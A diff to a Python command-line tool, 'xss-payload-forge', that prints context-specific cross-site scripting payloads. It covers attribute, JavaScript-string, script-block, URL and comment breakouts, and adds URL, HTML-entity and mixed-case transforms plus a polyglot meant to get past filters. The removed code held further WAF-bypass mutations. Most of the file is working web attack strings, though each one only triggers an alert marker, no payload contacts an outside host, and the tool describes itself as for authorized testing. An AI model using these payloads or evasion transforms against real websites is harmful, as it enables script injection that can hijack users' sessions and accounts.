@@ -1,199 +1,212 @@
 #!/usr/bin/env python3
+# xss-payload-forge
+#
+# Generates XSS payloads that actually fit the context the input lands in.
+# Where your marker comes back decides what you need: breaking out of a
+# double-quoted attribute is a different payload from breaking out of a JS
+# string or sitting in an href. So you tell it the context (or ask for all of
+# them) and it builds payloads that break out of exactly that.
+#
+# It only prints strings. It never sends anything anywhere.
+
 import argparse
 import json
 import random
+import re
 import string
-from dataclasses import dataclass, asdict
-from html import escape as html_escape
+import sys
 from urllib.parse import quote
 
+CONTEXTS = ("html", "attr_double", "attr_single", "attr_unquoted",
+            "js_string_double", "js_string_single", "js_block", "url", "comment")
 
-# ----------------------------
-# Core transforms / encoders
-# ----------------------------
-def url_encode_once(s: str) -> str:
+CONTEXT_HELP = {
+    "html": "between tags, e.g. <div>HERE</div>",
+    "attr_double": 'inside a double-quoted attribute, e.g. value="HERE"',
+    "attr_single": "inside a single-quoted attribute, e.g. value='HERE'",
+    "attr_unquoted": "inside an unquoted attribute, e.g. value=HERE",
+    "js_string_double": 'inside a double-quoted JS string, e.g. var x="HERE"',
+    "js_string_single": "inside a single-quoted JS string, e.g. var x='HERE'",
+    "js_block": "inside a <script> block but not in a string",
+    "url": "in a URL sink, e.g. href=\"HERE\"",
+    "comment": "inside an HTML comment, <!-- HERE -->",
+}
+
+
+def marker(n=5):
+    return "x" + "".join(random.choice(string.ascii_lowercase + string.digits) for _ in range(n))
+
+
+def call(m):
+    # the thing that proves execution; swap for your own if alert is filtered
+    return "alert('%s')" % m
+
+
+def payloads_for(ctx, m):
+    """Return (payload, note) pairs that escape `ctx` and run `call(m)`."""
+    c = call(m)
+    out = []
+
+    if ctx == "html":
+        out += [
+            ("<svg onload=%s>" % c, "svg onload, shortest reliable one"),
+            ("<img src=x onerror=%s>" % c, "img onerror, works when svg is stripped"),
+            ("<script>%s</script>" % c, "only if script tags survive"),
+            ("<details open ontoggle=%s>" % c, "handler that fires without interaction"),
+        ]
+    elif ctx == "attr_double":
+        out += [
+            ('"><svg onload=%s>' % c, "close the attribute and the tag, then inject"),
+            ('" onmouseover="%s' % c, "stay in the tag, add an event handler"),
+            ('" autofocus onfocus="%s' % c, "fires on load, no user action"),
+        ]
+    elif ctx == "attr_single":
+        out += [
+            ("'><svg onload=%s>" % c, "close the attribute and the tag, then inject"),
+            ("' onmouseover='%s" % c, "stay in the tag, add an event handler"),
+            ("' autofocus onfocus='%s" % c, "fires on load, no user action"),
+        ]
+    elif ctx == "attr_unquoted":
+        out += [
+            (" onmouseover=%s " % c, "no quote to close, just add a handler"),
+            ("><svg onload=%s>" % c, "if > is allowed, break the tag"),
+        ]
+    elif ctx == "js_string_double":
+        out += [
+            ('";%s;//' % c, "close the string, run, comment out the rest"),
+            ('"-%s-"' % c, "keep the expression valid with subtraction"),
+            ('</script><svg onload=%s>' % c, "break out of the script element entirely"),
+        ]
+    elif ctx == "js_string_single":
+        out += [
+            ("';%s;//" % c, "close the string, run, comment out the rest"),
+            ("'-%s-'" % c, "keep the expression valid with subtraction"),
+            ("</script><svg onload=%s>" % c, "break out of the script element entirely"),
+        ]
+    elif ctx == "js_block":
+        out += [
+            ("%s" % c, "already in script, just run"),
+            ("}%s{" % c, "if you landed inside a block"),
+            ("</script><svg onload=%s>" % c, "or leave the script context"),
+        ]
+    elif ctx == "url":
+        out += [
+            ("javascript:%s" % c, "javascript: URI in an href/src sink"),
+            ("data:text/html,<svg onload=%s>" % c, "data: URI where it is allowed"),
+        ]
+    elif ctx == "comment":
+        out += [
+            ("--><svg onload=%s>" % c, "close the comment first"),
+        ]
+    return out
+
+
+# --- transforms you can layer on (all reversible / valid, no fake tricks) ---
+def enc_url(s):
     return quote(s, safe="")
 
-def url_encode_twice(s: str) -> str:
+
+def enc_url_double(s):
     return quote(quote(s, safe=""), safe="")
 
-def html_entity_encode_basic(s: str) -> str:
-    # Encode only special characters to keep it readable
-    return (s.replace("&", "&amp;")
-             .replace("<", "&lt;")
-             .replace(">", "&gt;")
-             .replace('"', "&quot;")
-             .replace("'", "&#x27;"))
 
-def random_case(s: str) -> str:
-    out = []
-    for ch in s:
-        if ch.isalpha():
-            out.append(ch.upper() if random.random() < 0.5 else ch.lower())
-        else:
-            out.append(ch)
-    return "".join(out)
-
-def insert_html_comments(s: str) -> str:
-    # simple obfuscation: split tags/keywords with comments
-    # e.g. <svg/onload=alert(1)> -> <sv<!--x-->g/onlo<!--x-->ad=alert(1)>
-    needles = ["svg", "script", "onload", "onerror", "alert"]
-    for n in needles:
-        s = s.replace(n, n[:2] + "<!--x-->" + n[2:])
-    return s
-
-def space_to_tabs_newlines(s: str) -> str:
-    return s.replace(" ", random.choice(["\t", "\n", "\r\n"]))
-
-def null_byte_injection(s: str) -> str:
-    # sometimes used in legacy filters; harmless as a string generator
-    return s.replace("on", "o%00n")
-
-def add_random_prefix_suffix(s: str) -> str:
-    # useful when you want to embed into contexts
-    pre = random.choice(['"', "'", ">", "]]>", "</title>"])
-    suf = random.choice(["", "<!--", "/*", "//"])
-    return pre + s + suf
-
-def gen_marker(length=6) -> str:
-    return "X" + "".join(random.choice(string.ascii_letters + string.digits) for _ in range(length))
+def enc_html_entities(s):
+    # numeric entities survive in most HTML attribute contexts
+    return "".join("&#x%x;" % ord(ch) if ch in "<>\"'&=/" else ch for ch in s)
 
 
-# ----------------------------
-# Base payload templates
-# ----------------------------
-def base_payloads(marker: str):
-    # Keep to safe, standard patterns for reflected contexts
-    return [
-        f'"><svg/onload=alert("{marker}")>',
-        f"'><svg/onload=alert('{marker}')>",
-        f"</script><svg/onload=alert('{marker}')>",
-        f'"><img src=x onerror=alert("{marker}")>',
-        f"<svg><script>alert('{marker}')</script>",
-        f'"><iframe srcdoc="<svg onload=alert(`{marker}`)>"></iframe>',
-    ]
+# HTML tag and attribute names are case-insensitive; JS identifiers (alert) are
+# NOT, so only fold the case of these known structural tokens and leave code and
+# the marker alone - otherwise you ship a payload that no longer runs.
+_CASE_TOKENS = ("svg", "img", "script", "iframe", "details", "body", "onload",
+                "onerror", "onmouseover", "onfocus", "autofocus", "ontoggle",
+                "src", "open")
 
 
-# ----------------------------
-# WAF-bypass variations (heuristic)
-# ----------------------------
-WAF_VARIANTS = [
-    ("random_case", random_case),
-    ("html_comments", insert_html_comments),
-    ("weird_whitespace", space_to_tabs_newlines),
-    ("null_byte_like", null_byte_injection),
-    ("prefix_suffix", add_random_prefix_suffix),
-]
-
-ENCODINGS = [
-    ("raw", lambda x: x),
-    ("url", url_encode_once),
-    ("double_url", url_encode_twice),
-    ("html_entities", html_entity_encode_basic),
-]
-
-@dataclass
-class PayloadItem:
-    category: str
-    variant: str
-    encoding: str
-    payload: str
-    note: str
-
-def generate(count_base: int, enable_waf: bool, enable_enc: bool, seed: int | None):
-    if seed is not None:
-        random.seed(seed)
-
-    marker = gen_marker()
-    bases = base_payloads(marker)[:max(1, count_base)]
-
-    results: list[PayloadItem] = []
-
-    # Base payloads
-    for p in bases:
-        results.append(PayloadItem(
-            category="reflected_base",
-            variant="base",
-            encoding="raw",
-            payload=p,
-            note="Baseline reflected XSS payload template"
-        ))
-
-    # WAF variants
-    waf_list = WAF_VARIANTS if enable_waf else []
-    enc_list = ENCODINGS if enable_enc else [("raw", lambda x: x)]
-
-    for base in bases:
-        for vname, vfunc in waf_list:
-            mutated = vfunc(base)
-            for ename, enc in enc_list:
-                results.append(PayloadItem(
-                    category="waf_variant",
-                    variant=vname,
-                    encoding=ename,
-                    payload=enc(mutated),
-                    note="Heuristic WAF-evasion style mutation (manual validation required)"
-                ))
-
-    # Encoded base (without WAF) – useful for contexts
-    if enable_enc:
-        for base in bases:
-            for ename, enc in enc_list:
-                if ename == "raw":
-                    continue
-                results.append(PayloadItem(
-                    category="encoded_base",
-                    variant="base",
-                    encoding=ename,
-                    payload=enc(base),
-                    note="Encoded baseline payload for filter/context testing"
-                ))
-
-    meta = {
-        "marker": marker,
-        "counts": {
-            "base": len(bases),
-            "total": len(results),
-            "waf_enabled": enable_waf,
-            "encoding_enabled": enable_enc
-        },
-        "disclaimer": "Payloads are generated for authorized testing only. Always validate manually in context."
-    }
-
-    return meta, results
+def _fold(word):
+    return "".join(ch.upper() if random.random() < 0.5 else ch.lower() for ch in word)
 
 
-def main():
-    ap = argparse.ArgumentParser(description="Burp-like XSS Payload Generator (payload-only, no exploitation)")
-    ap.add_argument("-n", "--base-count", type=int, default=6, help="How many base templates to use (default 6)")
-    ap.add_argument("--no-waf", action="store_true", help="Disable WAF-bypass variants")
-    ap.add_argument("--no-enc", action="store_true", help="Disable encoding variants")
-    ap.add_argument("--seed", type=int, default=None, help="Random seed for reproducibility")
-    ap.add_argument("-o", "--out", default="payloads.json", help="Output JSON filename")
-    ap.add_argument("--print", action="store_true", help="Print payloads to stdout")
-    args = ap.parse_args()
+def mix_case(s):
+    def repl(mobj):
+        return _fold(mobj.group(0))
+    pattern = r"(?<![A-Za-z])(%s)(?![A-Za-z])" % "|".join(_CASE_TOKENS)
+    return re.sub(pattern, repl, s)
 
-    meta, items = generate(
-        count_base=args.base_count,
-        enable_waf=not args.no_waf,
-        enable_enc=not args.no_enc,
-        seed=args.seed,
-    )
 
-    output = {
-        "meta": meta,
-        "payloads": [asdict(i) for i in items]
-    }
+TRANSFORMS = {
+    "url": enc_url,
+    "double-url": enc_url_double,
+    "html-entities": enc_html_entities,
+    "mixed-case": mix_case,
+}
 
-    with open(args.out, "w", encoding="utf-8") as f:
-        json.dump(output, f, indent=2, ensure_ascii=False)
+# One payload that tries to survive several contexts at once. Handy as a first
+# shot before you know where the reflection lands.
+def polyglot(m):
+    c = call(m)
+    return ("jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */on%s=%s )//"
+            % ("mouseover", c))
 
-    if args.print:
-        for i in items:
-            print(i.payload)
 
-    print(f"[+] Generated {meta['counts']['total']} payload(s) -> {args.out}")
-    print(f"[i] Marker used: {meta['marker']}")
+def generate(contexts, m, transforms):
+    items = []
+    for ctx in contexts:
+        for payload, note in payloads_for(ctx, m):
+            items.append({"context": ctx, "payload": payload, "note": note,
+                          "transform": None})
+            for tname in transforms:
+                items.append({"context": ctx, "payload": TRANSFORMS[tname](payload),
+                              "note": note, "transform": tname})
+    return items
+
+
+def main(argv=None):
+    ap = argparse.ArgumentParser(
+        description="Build context-aware XSS payloads (generator only - sends nothing).")
+    ap.add_argument("-c", "--context", action="append", choices=CONTEXTS + ("all",),
+                    help="where the input is reflected (repeatable; default: all)")
+    ap.add_argument("-t", "--transform", action="append", choices=tuple(TRANSFORMS),
+                    help="also emit this encoding/obfuscation (repeatable)")
+    ap.add_argument("-m", "--marker", help="fixed marker instead of a random one "
+                                           "(so you can grep the reflection)")
+    ap.add_argument("--polyglot", action="store_true", help="just print one polyglot")
+    ap.add_argument("--list-contexts", action="store_true", help="explain the contexts")
+    ap.add_argument("--json", action="store_true", help="JSON output")
+    ap.add_argument("--seed", type=int, help="seed the RNG for reproducible output")
+    args = ap.parse_args(argv)
+
+    if args.list_contexts:
+        for name in CONTEXTS:
+            print("%-18s %s" % (name, CONTEXT_HELP[name]))
+        return 0
+
+    if args.seed is not None:
+        random.seed(args.seed)
+    m = args.marker or marker()
+
+    if args.polyglot:
+        print(polyglot(m))
+        return 0
+
+    chosen = args.context or ["all"]
+    contexts = CONTEXTS if "all" in chosen else tuple(dict.fromkeys(chosen))
+    items = generate(contexts, m, args.transform or [])
+
+    if args.json:
+        print(json.dumps({"marker": m, "payloads": items}, indent=2, ensure_ascii=False))
+    else:
+        print("# marker: %s  (look for it in the response to find the sink)\n" % m)
+        last = None
+        for it in items:
+            if it["context"] != last:
+                print("## %s - %s" % (it["context"], CONTEXT_HELP[it["context"]]))
+                last = it["context"]
+            tag = "" if not it["transform"] else "  [%s]" % it["transform"]
+            print("%s%s" % (it["payload"], tag))
+        print("\n# %d payload(s). Authorized testing only." % len(items))
+    return 0
+
 
 if __name__ == "__main__":
-    main()
+    sys.exit(main())
